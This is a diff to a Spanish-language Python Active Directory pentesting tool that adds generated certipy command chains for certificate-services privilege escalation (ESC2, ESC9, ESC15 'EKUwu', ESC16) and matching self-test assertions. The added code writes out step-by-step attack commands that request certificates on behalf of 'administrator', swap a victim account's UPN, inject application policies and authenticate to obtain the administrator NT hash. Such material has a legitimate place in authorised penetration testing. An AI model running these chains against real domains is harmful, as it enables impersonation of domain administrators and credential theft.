@@ -161,7 +161,7 @@ from pathlib import Path
 
 # Versión de la herramienta. Fuente única: la usan --version, el banner y el pie
 # del informe HTML. Mantener en sincronía con CHANGELOG.md y el tag de git.
-__version__ = "2.20.0"
+__version__ = "2.21.0"
 
 # ───────────────────────── Colores ─────────────────────────
 if sys.stdout.isatty() and os.name == "posix" and not os.environ.get("NO_COLOR"):
@@ -6425,16 +6425,16 @@ _ADCS_ESC_REF = [
     ("ESC2", "Plantilla con EKU 'Any Purpose' (o sin EKU) → el cert vale para cualquier fin, incluida la autenticación."),
     ("ESC3", "Plantilla de 'Enrollment Agent' → pide certs EN NOMBRE de otros usuarios (incl. privilegiados)."),
     ("ESC4", "ACL de la plantilla escribible (Write) → la reescribes para convertirla en ESC1 y luego la explotas."),
-    ("ESC5", "ACL débil en objetos PKI (objeto de la CA, contenedor NTAuthCertificates…) → control de toda la PKI."),
+    ("ESC5", "ACL débil en objetos PKI (objeto de la CA, contenedor NTAuthCertificates…) → control de toda la PKI. [certipy find NO lo detecta — ACLs vía BloodHound/dacledit]"),
     ("ESC6", "Flag EDITF_ATTRIBUTESUBJECTALTNAME2 en la CA → SAN arbitrario en CUALQUIER petición (ESC1 para todas las plantillas)."),
     ("ESC7", "ACL de la CA débil (ManageCA/ManageCertificates) → activas el flag SAN o apruebas peticiones pendientes tú mismo."),
     ("ESC8", "Relay NTLM contra el endpoint HTTP(S) de Web Enrollment de la CA → cert de la máquina/usuario coaccionado."),
     ("ESC9", "msPKI-Enrollment-Flag con NO_SECURITY_EXTENSION → el cert no lleva binding de SID, habilita mapeos débiles."),
-    ("ESC10", "Mapeos de certificado débiles por registro (CertificateMappingMethods / StrongCertificateBindingEnforcement) → suplantación."),
+    ("ESC10", "Mapeos de certificado débiles por registro (CertificateMappingMethods / StrongCertificateBindingEnforcement) → suplantación (UPN-swap como ESC9, auth Schannel -ldap-shell). [certipy find NO lo detecta — mira el registro del DC]"),
     ("ESC11", "Relay NTLM contra el endpoint RPC ICPR sin cifrado (IF_ENFORCEENCRYPTICERTREQUEST no fijado)."),
-    ("ESC12", "Clave de la CA en YubiHSM con el PIN en el registro → acceso shell al servidor CA = control de la CA."),
+    ("ESC12", "Clave de la CA en YubiHSM con el PIN en el registro → acceso shell al servidor CA = control de la CA. [certipy find NO lo detecta — requiere shell en el host de la CA]"),
     ("ESC13", "Issuance policy enlazada a un grupo AD (OID group link) → el cert concede la pertenencia a ese grupo."),
-    ("ESC14", "Escritura en altSecurityIdentities de una víctima → mapeo explícito débil = apropiación de esa cuenta."),
+    ("ESC14", "Escritura en altSecurityIdentities de una víctima → mapeo explícito débil = apropiación de esa cuenta. [certipy find NO lo detecta ni lo explota — mira altSecurityIdentities por LDAP/BloodHound]"),
     ("ESC15", "Application Policies en plantillas schema v1 (CVE-2024-49019 'EKUwu') → inyectas EKU/SAN arbitrarios."),
     ("ESC16", "Extensión de seguridad (SID) deshabilitada a nivel de CA (global) → como ESC9 pero para toda la CA."),
 ]
@@ -14281,6 +14281,9 @@ def _creds_enum(res, nxc, np, ip, u, secret, is_hash, local_auth, is_dc, port, d
                 _got_names = bool(_pcf["cas"] and _pcf["templates"])
                 _sub_note = ("" if _got_names
                              else " — sustituye CA_NAME/TEMPLATE por los nombres reales de la salida de 'certipy find'")
+                # NetBIOS del dominio (para -on-behalf-of 'NETBIOS\user' de ESC2/ESC3/ESC15): se aproxima
+                # con la 1ª etiqueta DNS en mayúsculas; el operador lo ajusta si el NetBIOS real difiere.
+                _nb = (domain.split(".")[0] or domain).upper()
                 if escs:
                     _adcs_crit = (
                         f"AD CS: plantilla(s) vulnerable(s) {', '.join(escs)} — revisa la salida cruda de 'certipy "
@@ -14356,7 +14359,6 @@ def _creds_enum(res, nxc, np, ip, u, secret, is_hash, local_auth, is_dc, port, d
                     # NetBIOS con contrabarra (se aproxima con la 1ª etiqueta DNS en mayúsculas; ajústalo
                     # si el NetBIOS difiere). Sintaxis confirmada (certipy/hackingarticles), no asumida.
                     if "ESC3" in escs:
-                        _nb = (domain.split(".")[0] or domain).upper()
                         res["next"].append(
                             f"certipy req -u {shlex.quote(u + '@' + domain)} {shown_sec} -ca {_ca0} -template {_tpl0} "
                             f"-dc-ip {ip}   # ESC3 paso 1/2: pide el cert de AGENTE de inscripción (sale "
@@ -14384,6 +14386,71 @@ def _creds_enum(res, nxc, np, ip, u, secret, is_hash, local_auth, is_dc, port, d
                             f"-upn administrator@{domain} -dc-ip {ip}   # ESC4 paso 2/2: ya es ESC1 → pide el cert "
                             f"suplantando a administrator (sale administrator.pfx) → 'certipy auth -pfx "
                             f"administrator.pfx -dc-ip {ip}'. RESTAURA la plantilla al acabar (cadena MANUAL)")
+                    # G11: ESC2 — plantilla con EKU 'Any Purpose' (o sin EKU): el cert vale para CUALQUIER
+                    # fin, así que sirve de AGENTE de inscripción igual que ESC3. Cadena de DOS pasos
+                    # (on-behalf-of) que el 'certipy req' genérico de arriba NO cubre. Verbatim de la wiki
+                    # de certipy (certipy no admite -p por fichero; va literal en el argv).
+                    if "ESC2" in escs:
+                        res["next"].append(
+                            f"certipy req -u {shlex.quote(u + '@' + domain)} {shown_sec} -ca {_ca0} -template {_tpl0} "
+                            f"-dc-ip {ip}   # ESC2 paso 1/2: pide el cert (EKU Any Purpose/sin EKU → vale para todo, "
+                            f"incl. de agente) → sale {(u or 'user')}.pfx (paso MANUAL)")
+                        res["next"].append(
+                            f"certipy req -u {shlex.quote(u + '@' + domain)} {shown_sec} -ca {_ca0} -template User "
+                            f"-pfx {shlex.quote((u or 'user'))}.pfx -on-behalf-of '{_nb}\\administrator' -dc-ip {ip}   "
+                            "# ESC2 paso 2/2: úsalo como agente para pedir EN NOMBRE DE administrator → "
+                            f"administrator.pfx → 'certipy auth -pfx administrator.pfx -dc-ip {ip}' (ajusta NETBIOS si "
+                            "difiere; cadena MANUAL)")
+                    # G12: ESC9 — msPKI-Enrollment-Flag con NO_SECURITY_EXTENSION: el cert emitido NO lleva
+                    # el SID (szOID_NTDS_CA_SECURITY_EXT), así que con binding débil en el DC el mapeo va por
+                    # UPN. Necesitas CONTROL de una cuenta 'víctima' inscribible (GenericWrite para cambiarle
+                    # el UPN, o shadow creds para su TGT). Flujo verbatim de la wiki de certipy: cambiar el
+                    # UPN de la víctima al sAMAccountName del objetivo ('administrator', SIN @dominio), pedir
+                    # el cert como ella, RESTAURAR el UPN, y auth con -username/-domain (el cert no trae SID).
+                    if "ESC9" in escs:
+                        res["next"].append(
+                            f"certipy account -u {shlex.quote(u + '@' + domain)} {shown_sec} -dc-ip {ip} -upn administrator "
+                            "-user VICTIMA update   # ESC9 paso 1/3: necesitas CONTROL de una cuenta VICTIMA inscribible "
+                            "(GenericWrite/shadow). Antes 'certipy account ... -user VICTIMA read' APUNTA su UPN real; "
+                            "aquí pones su UPN = sAMAccountName del objetivo ('administrator', SIN @dominio)")
+                        res["next"].append(
+                            f"KRB5CCNAME=VICTIMA.ccache certipy req -k -dc-ip {ip} -ca {_ca0} -template {_tpl0}   # ESC9 "
+                            "paso 2/3: pide el cert COMO la víctima (UPN=administrator; el cert sale SIN SID) → "
+                            "administrator.pfx. Si no tienes su pass, antes 'certipy shadow ... -account VICTIMA auto' "
+                            "saca su TGT (VICTIMA.ccache)")
+                        res["next"].append(
+                            f"certipy account -u {shlex.quote(u + '@' + domain)} {shown_sec} -dc-ip {ip} -upn VICTIMA@{domain} "
+                            f"-user VICTIMA update   # ESC9 paso 3/3: RESTAURA el UPN original de la víctima (¡no lo dejes "
+                            f"cambiado!), luego 'certipy auth -dc-ip {ip} -pfx administrator.pfx -username administrator "
+                            f"-domain {domain}' → hash NT de administrator (cadena MANUAL)")
+                    # G13: ESC15 — EKUwu (CVE-2024-49019): plantilla schema v1 con 'enrollee supplies subject'
+                    # en una CA SIN el parche de nov-2024. Se inyecta una Application Policy arbitraria con
+                    # '-application-policies' (UN guion, valor por nombre — verbatim de la wiki de certipy).
+                    # Escenario A: inyectas 'Client Authentication' + SAN administrator → cert directo.
+                    # Escenario B: inyectas 'Certificate Request Agent' y luego on-behalf-of (como ESC3).
+                    if "ESC15" in escs:
+                        res["next"].append(
+                            f"certipy req -u {shlex.quote(u + '@' + domain)} {shown_sec} -ca {_ca0} -template {_tpl0} "
+                            f"-upn administrator@{domain} -sid DOMAIN_SID-500 -application-policies 'Client Authentication' "
+                            f"-dc-ip {ip}   # ESC15/EKUwu (CA SIN parche nov-2024) escenario A: inyecta la policy de auth "
+                            "cliente en la plantilla v1 + SAN administrator → administrator.pfx → 'certipy auth -pfx "
+                            f"administrator.pfx -dc-ip {ip}' (sustituye DOMAIN_SID por el SID real; paso MANUAL)")
+                        res["next"].append(
+                            f"certipy req -u {shlex.quote(u + '@' + domain)} {shown_sec} -ca {_ca0} -template {_tpl0} "
+                            f"-application-policies 'Certificate Request Agent' -dc-ip {ip}   # ESC15 escenario B: inyecta "
+                            f"la policy de AGENTE → luego 'certipy req ... -template User -pfx {(u or 'user')}.pfx "
+                            f"-on-behalf-of '{_nb}\\administrator'' y 'certipy auth -pfx administrator.pfx' (cadena MANUAL)")
+                    # G14: ESC16 — la extensión de seguridad (SID) está desactivada en TODA la CA (no en una
+                    # plantilla): mismo flujo UPN-swap que ESC9 pero vale CUALQUIER plantilla de auth cliente.
+                    if "ESC16" in escs:
+                        res["next"].append(
+                            f"certipy account -u {shlex.quote(u + '@' + domain)} {shown_sec} -dc-ip {ip} -upn administrator "
+                            "-user VICTIMA update   # ESC16: la CA omite el SID en TODOS los certs → como ESC9 a nivel CA "
+                            "(cualquier plantilla de auth cliente sirve). Cadena: 'account ... -user VICTIMA read' (apunta "
+                            f"UPN) → este update → 'KRB5CCNAME=VICTIMA.ccache certipy req -k -dc-ip {ip} -ca {_ca0} "
+                            f"-template {_tpl0}' → 'account ... -upn VICTIMA@{domain} ... update' RESTAURA → 'certipy auth "
+                            f"-dc-ip {ip} -pfx administrator.pfx -username administrator -domain {domain}'. Necesita control "
+                            "de una víctima inscribible (cadena MANUAL)")
                     # ESC7 (+ G8 certsync): eres CA manager (ManageCA/ManageCertificates). Flujo
                     # multi-paso con 'certipy ca' (add-officer → habilitar SubCA → pedir → aprobar tu
                     # propia petición). Con la clave de la CA respaldada ('certipy ca -backup') puedes
@@ -14403,6 +14470,19 @@ def _creds_enum(res, nxc, np, ip, u, secret, is_hash, local_auth, is_dc, port, d
                             "— PASS placeholder, paso MANUAL/cualitativo")
                 elif re.search(r"Certificate Authorities", out or ""):
                     res["findings"].append(("info", "AD CS presente (hay CA) pero 'certipy find -vulnerable' no marcó plantillas vulnerables evidentes"))
+                # G15: certipy find NO detecta ESC5/ESC10/ESC12/ESC14 (lo dice su propia doc): si hay CA,
+                # recuérdalo para revisarlos A MANO — son justo los que un 'certipy find' limpio NO descarta.
+                # Un SOLO next (no uno por ESC) para no inflar el informe. Se emite tanto si hubo plantillas
+                # vulnerables como si no, porque estos cuatro van por otra vía (registro/ACLs/atributos).
+                if escs or re.search(r"Certificate Authorities", out or ""):
+                    res["next"].append(
+                        f"# AD CS presente: 'certipy find' NO detecta ESC5/ESC10/ESC12/ESC14 — míralos A MANO. "
+                        f"ESC10 (registro del DC CertificateMappingMethods/StrongCertificateBindingEnforcement débil → "
+                        f"mismo UPN-swap que ESC9 pero auth Schannel: 'certipy auth -pfx X.pfx -dc-ip {ip} -ldap-shell'). "
+                        f"ESC5 (ACL escribible en objetos PKI: objeto-equipo de la CA, contenedor NTAuthCertificates → "
+                        f"control de la PKI; míralo con BloodHound/dacledit). ESC14 (escritura en altSecurityIdentities "
+                        f"de una víctima → mapeo explícito; mira ese atributo por LDAP/BloodHound, certipy no lo explota). "
+                        f"ESC12 (shell en el host de la CA: clave en YubiHSM + PIN en registro) (paso MANUAL)")
             elif certipy and not domain:
                 res["next"].append(
                     f"certipy find -u {shlex.quote(u)}@DOMINIO {shown_sec} -dc-ip {ip} -vulnerable -stdout   # "
@@ -21881,15 +21961,16 @@ def selftest():
     assert "Secret123" in _esc1_maq_next[0]   # la credencial del operador, en claro por defecto (--hide-secrets la enmascara)
     assert not any("TEMPLATE_DENIED" in n for n in _cfind["next"])   # el fixture SOLO-ESC1 de arriba no la dispara (sin MAQ)
 
-    # 2.10.0 G6/G7/G8 + 2.20.0 G9/G10: fixture multi-ESC (ESC3/ESC4/ESC7/ESC11/ESC13) → agente de
-    # inscripción on-behalf-of (ESC3), reescritura de plantilla a ESC1 (ESC4), relay RPC (ESC11),
-    # issuance policy (ESC13), cadena CA-officer + backup/certsync (ESC7). Todo sugerencia MANUAL,
-    # nunca ejecutado. SIN ESC1/ESC6 aquí: comprueba que el req genérico NO mete -upn y que, aun así,
-    # el paso 2/2 de ESC4 sí lo lleva por su cuenta (reescrita ya es ESC1).
+    # Fixture multi-ESC (2.10.0 G6/7/8 + 2.20.0 G9/10 + 2.21.0 G11-15): ESC2/3/4/7/9/11/13/15/16 →
+    # agente Any-Purpose on-behalf-of (ESC2), agente de inscripción (ESC3), reescritura a ESC1 (ESC4),
+    # relay RPC (ESC11), issuance policy (ESC13), CA-officer + backup/certsync (ESC7), UPN-swap (ESC9),
+    # EKUwu/-application-policies (ESC15), SID-off a nivel CA (ESC16), + recordatorio de los que certipy
+    # NO detecta (ESC5/10/12/14). Todo sugerencia MANUAL, nunca ejecutado. SIN ESC1/ESC6 aquí: comprueba
+    # que el req genérico NO mete -upn y que, aun así, el paso 2/2 de ESC4 sí lo lleva por su cuenta.
     def _fake_ldap_multi_esc(cmd, timeout=None, quiet=False, **kw):
         if cmd[0] == "FAKE_CERTIPY":
             return 0, ("[*] Finding certificate templates\n"
-                       "[!] Vulnerable Certificate Templates: ESC3, ESC4, ESC7, ESC11, ESC13\n"
+                       "[!] Vulnerable Certificate Templates: ESC2, ESC3, ESC4, ESC7, ESC9, ESC11, ESC13, ESC15, ESC16\n"
                        "    Template Name                      : WebServer\n"
                        "[*] Found 1 Certificate Authority(s)\n"
                        "Certificate Authorities\n    0\n      CA Name  : corp-DC01-CA\n")
@@ -21924,6 +22005,27 @@ def selftest():
     _adcs_key_me = next(t for s, t in _mefind["findings"] if s == "critica" and "plantilla(s) vulnerable" in t)
     _gen_req = next(c for c in _mefind.get("_cmd_for", {}).get(_adcs_key_me, []) if "certipy req" in c)
     assert "-upn" not in _gen_req, _gen_req
+    # 2.21.0 G11: ESC2 — EKU Any Purpose → agente/on-behalf-of (misma mecánica que ESC3, 2 pasos)
+    assert any("ESC2 paso 1/2" in n for n in _mefind["next"])
+    _esc2_s2 = next(n for n in _mefind["next"] if "ESC2 paso 2/2" in n)
+    assert "-on-behalf-of 'INLANEFREIGHT\\administrator'" in _esc2_s2 and "-pfx wwhite.pfx" in _esc2_s2
+    # 2.21.0 G12: ESC9 — UPN-swap de una víctima (account update), req -k como ella, restaurar, auth
+    # con -username/-domain (el cert no trae SID). Verbatim de la wiki de certipy. Exactamente 3 next.
+    _esc9 = [n for n in _mefind["next"] if "ESC9 paso" in n]
+    assert len(_esc9) == 3, _esc9
+    assert any("certipy account" in n and "-upn administrator " in n and "-user VICTIMA update" in n for n in _esc9)
+    assert any("certipy req -k" in n and "administrator.pfx" in n for n in _esc9)
+    assert any("-username administrator -domain inlanefreight.local" in n for n in _esc9)
+    # 2.21.0 G13: ESC15/EKUwu — '-application-policies' (UN guion, valor por NOMBRE), escenarios A y B
+    _esc15 = [n for n in _mefind["next"] if "ESC15" in n]
+    assert any("-application-policies 'Client Authentication'" in n for n in _esc15)        # escenario A
+    assert any("-application-policies 'Certificate Request Agent'" in n for n in _esc15)    # escenario B
+    assert not any("--application-policies" in n for n in _mefind["next"])   # NUNCA doble guion (bug de muchas guías)
+    # 2.21.0 G14: ESC16 — como ESC9 pero a nivel CA (cualquier plantilla de auth cliente)
+    assert any("ESC16" in n and "-upn administrator " in n and "-user VICTIMA update" in n for n in _mefind["next"])
+    # 2.21.0 G15: recordatorio ÚNICO de los ESC que certipy find NO detecta (ESC5/10/12/14)
+    _blind = [n for n in _mefind["next"] if "NO detecta ESC5/ESC10/ESC12/ESC14" in n]
+    assert len(_blind) == 1 and "altSecurityIdentities" in _blind[0] and "-ldap-shell" in _blind[0]
     assert not any("-oids" in n for n in _mefind["next"])   # NO se inventa un flag que certipy no tiene
     assert not any("TEMPLATE_DENIED" in n for n in _mefind["next"])   # sin ESC1 → la rama MAQ no dispara
 
